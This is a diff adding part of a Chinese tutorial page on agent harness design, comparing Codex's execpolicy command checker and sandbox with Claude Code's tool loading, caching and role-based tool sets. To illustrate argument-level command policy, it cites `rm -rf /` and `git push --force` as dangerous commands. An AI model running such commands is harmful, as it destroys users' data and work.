+    <strong>关键在于它<em>看什么</em>：它看的是<em>参数</em>，不只是程序名。</strong>这一点值得停一秒——同样是 <code>rm</code>，<code>rm /tmp/a.txt</code> 和 <code>rm -rf /</code> 是天壤之别；同样是 <code>git</code>，<code>git status</code> 无害，<code>git push --force</code> 能毁掉别人一天的工作。<strong>所以「这个<em>工具</em>危不危险」这个问题根本问不出答案，只有「这条<em>命令</em>危不危险」才问得出来。</strong>——这正是 Codex 拒绝在工具定义里写「我是只读的 / 我会写文件」这类静态声明的原因：<em>那个声明在 shell 面前毫无意义。</em><br>
+    <strong>换个角度看：</strong>与其让每个工具自己贴一张「我是安全的」标签（谁贴谁自证清白，还容易骗人），不如在<em>唯一那个真正把命令交出去执行的地方</em>装一道检查器，把即将执行的那串字符拿过来审一遍。<em>——又是本页反复出现的那招：唯一出口 + 闸门。</em><br><br>
+    <strong>它跟沙箱是什么关系？两道独立的防线，一前一后：</strong>
+    <ul>
+      <li><strong><code>execpolicy</code>（判断层）</strong>：命令<em>还没跑</em>，先在<em>规则层面</em>问一句「该不该跑」。它可以在命令出手之前就把它摁住。</li>
+      <li><strong>沙箱（兜底层）</strong>：命令<em>真跑起来之后</em>，用操作系统级的手段限制它<em>能</em>干什么（能碰哪些目录、能不能联网）。<em>就算判断层看走了眼，它也翻不出沙箱这堵墙。</em></li>
+    </ul>
+    <strong>为什么要两道？因为「判断」总有可能出错，而「隔离」不需要正确判断也能兜住底。</strong>——本页的老朋友：<em>fail closed，往关死的方向失败。</em><br><br>
+    <strong>本页你只需要知道到这个程度：<code>execpolicy</code> ＝「在执行前，按命令的实际内容判决 放行 / 询问 / 禁止」的那个模块。</strong>它的规则怎么写、沙箱在 Linux 和 macOS 上分别怎么实现、审批链路怎么跟 guardian 审查员接上——那是下一页 <a href="04-policy-sandbox.html">04 · Policy &amp; Sandbox</a> 的整篇正题。
+  </div>
+
+  <h2>如果我自己写 harness，从这一页内化什么</h2>
+
+  <ol>
+    <li><strong>把工具当「常驻税」，不是「API 目录」。</strong>每个 schema 都在每一次请求里花你的 context 预算。默认全带上，工具一多必爆——<em>从第一天就为渐进式披露留位置。</em></li>
+    <li><strong>渐进式披露是标准答案，而且形状已经收敛：</strong>少数核心工具常驻 + 其余延迟（<code>defer_loading</code>）+ 一个检索元工具（<code>tool_search</code>）。两个独立团队走到同一个方案、连字段名都撞了，不是巧合。检索用<strong>本地词法</strong>（BM25 / 关键词打分）就够，别急着上向量嵌入。</li>
+    <li><strong>字节稳定性是 prompt cache 的生命线，它比省体积更值钱。</strong>排序要确定（分区排序 / <code>BTreeMap</code>）；schema 首次渲染就冻结；任何「观测用」的改写只动副本；已经做出的裁剪决策要<em>永久冻结、原样重放</em>；撞名要用哈希而不是序号。</li>
+    <li><strong>能不给模型看的，一开始就别给它看。</strong>deny 规则在装配阶段就把工具摘掉（比「调了再拒绝」更省、更彻底）；没准备好的工具（LSP 未初始化）先藏起来；beta 字段在唯一出口做白名单剥离。</li>
+    <li><strong>工具不只是负债，也是权力——按角色裁剪工具集。</strong>guardian 审查会话只给三个工具、协调者模式只给四个、子代理有白名单。<em>一个只需要「看看再下判断」的角色，不该拿到 <code>apply_patch</code>。</em></li>
+    <li><strong>野 schema 要么压缩它，要么给描述上硬预算。</strong>抄 Codex 的「递进式有损 pass + 字节预算代理」，或抄 CC 的「每个动态列表自管体积（1% context + 250 字符/条）」。二选一，<em>别放任第三方 schema 裸奔</em>。第三方的自我申报（MCP annotations）只能当提示，不能当保证——<strong>没申报就按最坏情况算。</strong></li>
+    <li><strong>别指望 <code>outputSchema</code> 约束模型</strong>——它对模型不可见。要契约就写进 description，或做一个专门的结构化输出工具。</li>
+    <li><strong>schema 对外严格、客户端偷偷宽容</strong>（<code>semanticNumber</code> 式）：容错是不可见的客户端行为，声明给模型的类型依然干净。</li>
+    <li><strong>错误信息是写给模型看的文档。</strong>「schema 没发给你，请先 <code>ToolSearch select:&lt;name&gt;</code> 再重试」——把排障步骤直接塞进 <code>tool_use_error</code>。宁可无害地满足模型的错误请求，也别让它陷进重试死循环。</li>
+    <li><strong>大结果要变成指针，不是值。</strong>超阈值就落盘、给预览 + 路径，让模型自己决定要不要读回来。<em>但别对 Read 这么干——那是循环。而且这种「逻辑上不成立」的行为，连你的远程开关都不该有权限打开。</em></li>
+    <li><strong>加工具的成本必须显式、可 grep。</strong>两边都拒绝派生宏和自动注册，宁可多改四个文件——因为「这一轮模型到底能看到什么」是 harness 里最要命的问题，它不能藏在魔法里。</li>
+  </ol>
+
+  <div class="rel">
+    <h4>相关</h4>
+    <ul>
+    <li><a href="../foundations/f2-how-llm-is-called.html">前置2 · LLM 怎么被调用</a>（messages / role / tool_use / context window）</li>
+    <li><a href="../foundations/f3-reading-ts-rust-for-cpp.html">前置3 · 读这两个项目要认的 TS / Rust 语法速览</a></li>
+    <li><a href="04-policy-sandbox.html">04 · Policy &amp; Sandbox</a>（hooks 与权限的完整规则引擎）</li>
+    <li><a href="../concepts/02-agent-loop.html">02 · Agent Loop</a></li>
+    <li><a href="../deep-dives/q2-tool-schema-wire.html">Q2 · 工具以何形式告诉 LLM</a></li>
+    <li><a href="../deep-dives/q3-long-output.html">Q3 · 超长输出怎么截</a></li>
+    </ul>
+  </div>
+
+  <div class="foot">
+    源码分析基于 <a href="https://github.com/Rito-w/ClaudeCode">Rito-w/ClaudeCode</a> 与 <a href="https://github.com/openai/codex">openai/codex</a>。行号以各自 checkout 为准。
+  </div>
+
+</div>
+</body>
+</html>
